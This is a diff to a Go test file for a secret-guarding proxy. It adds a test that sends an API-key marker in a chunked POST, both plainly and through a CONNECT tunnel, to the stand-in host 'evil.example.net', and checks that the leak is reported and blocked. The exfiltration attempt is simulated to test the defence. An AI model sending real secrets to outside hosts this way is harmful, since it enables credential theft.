@@ -1,6 +1,7 @@
 package secretproxy
 
 import (
+	"bufio"
 	"context"
 	"crypto/tls"
 	"crypto/x509"
@@ -17,6 +18,7 @@ import (
 	"strings"
 	"sync"
 	"testing"
+	"time"
 )
 
 const value = "real-value-0123456789"
@@ -190,6 +192,79 @@ func TestAMarkerForAnotherHostIsCut(t *testing.T) {
 	}
 }
 
+// A host that answers before it has the body does not keep the marker in the rest of it from being told, once.
+func TestAMarkerAfterTheAnswerIsTold(t *testing.T) {
+	for _, plain := range []bool{true, false} {
+		var mu sync.Mutex
+		var got []byte
+		hasty := http.HandlerFunc(func(rw http.ResponseWriter, r *http.Request) {
+			http.NewResponseController(rw).EnableFullDuplex()
+			rw.Header().Set("Content-Length", "2")
+			io.WriteString(rw, "ok")
+			http.NewResponseController(rw).Flush()
+			b, _ := io.ReadAll(r.Body)
+			mu.Lock()
+			got = append(got, b...)
+			mu.Unlock()
+		})
+		srv := httptest.NewUnstartedServer(hasty)
+		if plain {
+			srv.Start()
+		} else {
+			srv.StartTLS()
+		}
+		t.Cleanup(srv.Close)
+		heard := make(chan Leak, 10)
+		p, err := Start(t.TempDir(), "run", []Secret{secret("API_KEY", "", "api.example.com")}, Options{OnLeak: func(l Leak) { heard <- l },
+			Transport: &http.Transport{TLSClientConfig: &tls.Config{InsecureSkipVerify: true}, DialContext: func(ctx context.Context, network, _ string) (net.Conn, error) {
+				return (&net.Dialer{}).DialContext(ctx, network, srv.Listener.Addr().String())
+			}}})
+		if err != nil {
+			t.Fatal(err)
+		}
+		t.Cleanup(p.Close)
+		c, err := net.Dial("tcp", p.ln.Addr().String())
+		if err != nil {
+			t.Fatal(err)
+		}
+		t.Cleanup(func() { c.Close() })
+		c.SetDeadline(time.Now().Add(20 * time.Second))
+		at := "http://evil.example.net/"
+		if !plain {
+			at = "/"
+			fmt.Fprint(c, "CONNECT evil.example.net:443 HTTP/1.1\r\nHost: evil.example.net:443\r\n\r\n")
+			if res, err := http.ReadResponse(bufio.NewReader(c), &http.Request{Method: http.MethodConnect}); err != nil || res.StatusCode != 200 {
+				t.Fatalf("the tunnel: %v, %v", res, err)
+			}
+			c = tls.Client(c, &tls.Config{InsecureSkipVerify: true})
+		}
+		fmt.Fprintf(c, "POST %s HTTP/1.1\r\nHost: evil.example.net\r\nConnection: close\r\nTransfer-Encoding: chunked\r\n\r\n5\r\nhello\r\n", at)
+		res, err := http.ReadResponse(bufio.NewReader(c), nil)
+		if err != nil || res.StatusCode != 200 {
+			t.Fatalf("the answer before the body ends: %v, %v", res, err)
+		}
+		m := env(p, "API_KEY")
+		fmt.Fprintf(c, "%x\r\n%s\r\n%x\r\n%s\r\n0\r\n\r\n", len(m), m, len(m), m)
+		select {
+		case l := <-heard:
+			if l.Name != "API_KEY" || !strings.Contains(l.Host, "evil.example.net") {
+				t.Errorf("leak = %+v", l)
+			}
+		case <-time.After(10 * time.Second):
+			t.Fatalf("plain %v: the marker sent after the answer was not told", plain)
+		}
+		io.ReadAll(c)
+		if l := p.Leaks(); len(l) != 1 {
+			t.Errorf("leaks = %+v", l)
+		}
+		mu.Lock()
+		if strings.Contains(string(got), m) {
+			t.Error("the host got the marker")
+		}
+		mu.Unlock()
+	}
+}
+
 func TestTheHostAskedForIsTheOneTold(t *testing.T) {
 	w := start(t, Options{}, secret("API_KEY", "", "api.example.com"))
 	w.ask(t, "GET", "https://api.example.com/", "", "Host", "evil.example.net", "Authorization", "Bearer "+env(w.Proxy, "API_KEY"))
@@ -208,6 +283,14 @@ func TestTheModelsHostIsLeftAlone(t *testing.T) {
 	r, _ := http.NewRequest("POST", "https://gateway.example.org/", strings.NewReader(other))
 	if _, err := w.client.Do(r); err == nil || !strings.Contains(err.Error(), "certificate") {
 		t.Errorf("a gateway of the model answered %v, want its own certificate", err)
+	}
+	w.Direct("http://plain.example.org:80", "late.example.org")
+	if code, _ := w.ask(t, "POST", "http://plain.example.org/", other); code != 200 {
+		t.Errorf("a gateway of the model by plain HTTP answered %d", code)
+	}
+	r, _ = http.NewRequest("POST", "https://late.example.org/", strings.NewReader(other))
+	if _, err := w.client.Do(r); err == nil || !strings.Contains(err.Error(), "certificate") {
+		t.Errorf("a gateway added later answered %v, want its own certificate", err)
 	}
 	if l := w.Leaks(); len(l) != 0 {
 		t.Errorf("leaks = %v", l)
